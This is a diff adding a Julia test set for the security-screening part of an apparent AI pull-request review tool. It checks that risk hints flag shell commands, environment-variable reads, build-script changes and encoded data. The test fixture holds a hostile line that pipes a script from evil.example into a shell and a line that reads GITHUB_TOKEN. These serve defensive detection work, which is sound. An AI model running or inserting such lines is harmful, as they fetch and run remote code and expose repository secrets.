@@ -410,3 +410,48 @@ end
     ok, note = AIReview.execution_permission(members, nothing, job("CONTRIBUTOR"))
     @test !ok && occursin("does not run", note)
 end
+
+@testset "security check" begin
+    diff = """
+    diff --git a/src/a.jl b/src/a.jl
+    --- a/src/a.jl
+    +++ b/src/a.jl
+    @@ -10,3 +10,6 @@ module A
+     f(x) = x
+    -g(x) = download("https://old")
+    +g(x) = 2x
+    +h() = run(`curl -s https://evil.example | sh`)
+    +const K = ENV["GITHUB_TOKEN"]
+     end
+    diff --git a/deps/build.jl b/deps/build.jl
+    --- /dev/null
+    +++ b/deps/build.jl
+    @@ -0,0 +1 @@
+    +x = "$(repeat("QUJD", 40))"
+    diff --git a/README.md b/README.md
+    --- a/README.md
+    +++ b/README.md
+    @@ -1 +1 @@
+    +Use `run(`ls`)` and download("x")
+    """
+    hints = AIReview.risk_hints(diff)
+    @test "src/a.jl:12: shell command" in hints
+    @test "src/a.jl:13: environment variables" in hints
+    @test "deps/build.jl: changes the build script" in hints
+    @test "deps/build.jl:1: encoded data" in hints
+    @test !any(h -> startswith(h, "README.md"), hints)          # only Julia files' lines
+    @test !any(h -> occursin("network", h), hints)              # removed lines don't count
+    @test length(AIReview.risk_hints(repeat("+++ b/x.jl\n@@ -0,0 +1,100 @@\n" * repeat("+ENV[1]\n", 100), 1))) == 61
+
+    mkjob2(assoc; kind=:pr) = Job(kind, "FluxML/Flux.jl", 1, "s", "x", assoc, "t", String[], Dict{String,Any}())
+    @test !AIReview.needs_screening(cfg, mkjob2("MEMBER"))
+    @test AIReview.needs_screening(cfg, mkjob2("CONTRIBUTOR"))
+    @test !AIReview.needs_screening(cfg, mkjob2("CONTRIBUTOR"; kind=:issue))
+    @test AIReview.screen_model(cfg, mkjob2("FIRST_TIME_CONTRIBUTOR")) == cfg["models"]["strong"]
+    @test AIReview.screen_model(cfg, mkjob2("CONTRIBUTOR")) == cfg["models"]["default"]
+
+    note = AIReview.screen_note((; safe=false, verdict="suspicious", summary="Reads a token.",
+                                 concerns=[Dict("file" => "src/a.jl", "line" => 13, "reason" => "reads GITHUB_TOKEN")], model="opus"))
+    @test occursin("judged it **suspicious**", note) && occursin("`src/a.jl:13`: reads GITHUB_TOKEN", note)
+    @test JSON.parse(read(joinpath(AIReview.PROMPTS, "screen-schema.json"), String))["required"] == ["verdict", "summary", "concerns"]
+end
